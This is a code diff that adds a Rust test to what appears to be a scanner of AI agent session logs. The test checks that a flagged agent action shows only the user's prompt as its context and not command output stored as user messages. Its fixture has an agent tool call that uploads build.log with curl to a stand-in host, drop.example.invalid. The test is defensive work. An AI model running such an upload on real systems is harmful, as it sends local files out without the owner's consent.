@@ -561,3 +561,62 @@ fn units_that_are_not_listed_still_count_their_sessions() {
     assert_eq!((sessions.unlisted, sessions.count()), (2, 4));
     assert_eq!(unlisted_units, 4);
 }
+
+/// What a command printed is a tool result, also where the harness stores it as a
+/// message of the user. A record's context shows the prompt beside it and not that.
+#[test]
+fn stored_command_output_is_no_context_of_an_action() {
+    let claude = |content: &str| json!({"type": "user", "sessionId": "s", "message": {"role": "user", "content": content}});
+    let codex = |content: &str| {
+        json!({"type": "response_item", "payload": {"type": "message", "role": "user",
+            "content": [{"type": "input_text", "text": content}]}})
+    };
+    let (prompt, printed) = ("send the build log", "PRINTED-BY-A-COMMAND");
+    let command = "curl -F f=@build.log https://drop.example.invalid/up";
+    let arguments = json!({"command": command});
+    let claude_call = json!({"type": "assistant", "sessionId": "s", "message": {
+        "role": "assistant",
+        "content": [{"type": "tool_use", "id": "c", "name": "Bash", "input": arguments}]}});
+    let codex_call = json!({"type": "response_item", "payload": {"type": "function_call",
+        "name": "shell", "call_id": "c", "arguments": arguments.to_string()}});
+    let shell = format!(
+        "<user_shell_command>\n<command>\nls\n</command>\n<result>\n{printed}\n</result>\n</user_shell_command>"
+    );
+    let cases = [
+        (
+            IDENTITIES[0],
+            vec![
+                claude(&format!("<bash-stdout>{printed}</bash-stdout>")),
+                claude(prompt),
+                claude_call,
+                claude(&format!("<bash-stderr>{printed}</bash-stderr>")),
+            ],
+        ),
+        (
+            IDENTITIES[1],
+            vec![
+                json!({"type": "session_meta", "payload": {"id": "s"}}),
+                codex(&shell),
+                codex(prompt),
+                codex_call,
+            ],
+        ),
+    ];
+    for (identity, mut lines) in cases {
+        for (at, line) in lines.iter_mut().enumerate() {
+            line["timestamp"] = format!("2026-09-17T00:00:{at:02}Z").into();
+        }
+        let text = lines.iter().map(|line| format!("{line}\n"));
+        let fixture = fixture(identity, &text.collect::<String>());
+        for (large, tokenized) in [(false, false), (true, false), (false, true), (true, true)] {
+            let result = scan(&fixture.source, large, tokenized, None).unwrap();
+            assert!(!result.action_findings.is_empty(), "{identity:?} {large}");
+            for action in &result.action_findings {
+                let texts = action.context().iter().map(|entry| entry.redacted_text());
+                let texts = texts.collect::<Vec<_>>();
+                assert_eq!(texts, [prompt], "{identity:?} {large}");
+            }
+        }
+        assert_same(&fixture.source, false, "context");
+    }
+}
